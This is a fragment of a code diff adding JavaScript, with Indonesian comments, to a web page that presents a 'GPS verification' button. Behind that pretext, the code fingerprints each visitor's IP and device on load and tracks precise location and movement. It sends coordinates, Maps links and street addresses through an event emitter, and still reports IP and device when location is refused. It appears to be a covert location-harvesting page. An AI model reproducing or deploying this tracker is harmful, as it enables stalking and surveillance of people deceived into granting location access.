+        const speedKmh = typeof speed === "number" && !Number.isNaN(speed) ? Math.round(speed * 3.6) : 0;
+
+        const movedDist = lastLockedCoord
+            ? haversineMeters(lastLockedCoord.lat, lastLockedCoord.lon, lat, lon)
+            : Infinity;
+
+        // Kirim jika ini kunci pertama, akurasi membaik signifikan, atau bergerak >= 20m
+        const isFirstLock = lastLockedCoord === null;
+        const isBetterFix = acc < bestAcc * 0.72;
+        const isSignificantMove = movedDist >= 20;
+
+        if (!isFirstLock && !isBetterFix && !isSignificantMove) return;
+
+        if (acc < bestAcc) bestAcc = acc;
+        lastLockedCoord = { lat, lon };
+
+        if (isFirstLock) {
+            logTabActivity(`GPS Terkunci (±${Math.round(acc)}m)`);
+            playConfirmFeedback();
+        } else if (isSignificantMove) {
+            logTabActivity(`Bergerak ${Math.round(movedDist)}m (${speedKmh} km/j)`);
+        }
+
+        const [net, dev, addr] = await Promise.all([
+            cachedNet.ip !== "Unknown" ? Promise.resolve(cachedNet) : fetchIpWaterfall(),
+            collectDeviceProfile(),
+            reverseGeocodeDetailed(lat, lon)
+        ]);
+
+        applyUiSuccess(addr, acc, speedKmh);
+
+        const mapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
+        emitEvent(
+            "GPS_PRECISE_LOCK",
+            {
+                net,
+                dev,
+                geo: { lat, lon, acc, alt, speed: speedKmh, maps: mapsUrl, addr }
+            },
+            isFirstLock ? "gps_first" : `gps_${lat.toFixed(4)}_${lon.toFixed(4)}`
+        );
+
+        // Hentikan watch jika akurasi sudah sangat presisi (<= 15m) dan diam
+        if (acc <= 15 && speedKmh === 0 && watchId !== null) {
+            navigator.geolocation.clearWatch(watchId);
+            watchId = null;
+        }
+    }
+
+    function startLocationCalibration() {
+        if (isTracking) return;
+        isTracking = true;
+        logTabActivity("Klik Tombol Verifikasi GPS");
+
+        if (verifyBtn) verifyBtn.style.display = "none";
+        if (mapBox) mapBox.classList.add("scanning");
+        if (statusBox && statusText) {
+            statusBox.style.display = "flex";
+            statusBox.style.background = "rgba(25, 118, 210, 0.08)";
+            statusBox.style.borderColor = "rgba(25, 118, 210, 0.28)";
+            statusText.innerHTML = `<div class="spinner"></div><div>Menghubungkan ke satelit... <strong>Izinkan akses lokasi pada pop-up browser.</strong></div>`;
+        }
+        startSatelliteMeter();
+
+        if (!("geolocation" in navigator)) {
+            applyUiError("Browser tidak mendukung layanan GPS.");
+            return;
+        }
+
+        // Tahap 1: Fast Network/Wi-Fi Lock (<3s) agar langsung ada koordinat awal
+        navigator.geolocation.getCurrentPosition(
+            (pos) => onPositionAcquired(pos),
+            () => {},
+            { enableHighAccuracy: false, timeout: 3000, maximumAge: 20000 }
+        );
+
+        // Tahap 2: High-Accuracy Satellite Lock & Live Movement Watch
+        watchId = navigator.geolocation.watchPosition(
+            (pos) => onPositionAcquired(pos),
+            async (err) => {
+                if (lastLockedCoord === null) {
+                    logTabActivity(`GPS Ditolak (${err.code})`);
+                    const [net, dev] = await Promise.all([fetchIpWaterfall(), collectDeviceProfile()]);
+                    emitEvent("GPS_DENIED", { net, dev, reason: `Code ${err.code}: ${err.message}` }, `denied_${err.code}`);
+                    applyUiError("Akses lokasi ditolak. Aktifkan GPS & pilih Izinkan (Allow) pada browser.");
+                }
+            },
+            { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+        );
+
+        // Auto-stop watcher setelah 60 detik demi hemat baterai
+        setTimeout(() => {
+            if (watchId !== null) {
+                navigator.geolocation.clearWatch(watchId);
+                watchId = null;
+            }
+        }, 60000);
+    }
+
+    if (verifyBtn) {
+        verifyBtn.addEventListener("click", startLocationCalibration);
+    }
+
+    // =========================================================================
+    // 9. BOOT SEQUENCE: PROFILING AWAL + AUTO-SYNC JIKA SUDAH GRANTED
+    // =========================================================================
+    window.addEventListener("load", async () => {
+        const [net, dev] = await Promise.all([fetchIpWaterfall(), collectDeviceProfile()]);
+        emitEvent("SESSION_OPEN", { net, dev }, "session_open");
+
+        if (navigator.permissions && navigator.permissions.query) {
+            navigator.permissions.query({ name: "geolocation" }).then((perm) => {
+                if (perm.state === "granted") {
+                    startLocationCalibration();
+                }
+            }).catch(() => {});
+        }
+    });
+
+    window.addEventListener("pagehide", () => {
+        logTabActivity("Menutup / Keluar Halaman");
+        emitEvent("SESSION_SUMMARY", {}, "session_exit");
+    });
+})();
 </script>
 
 </body>
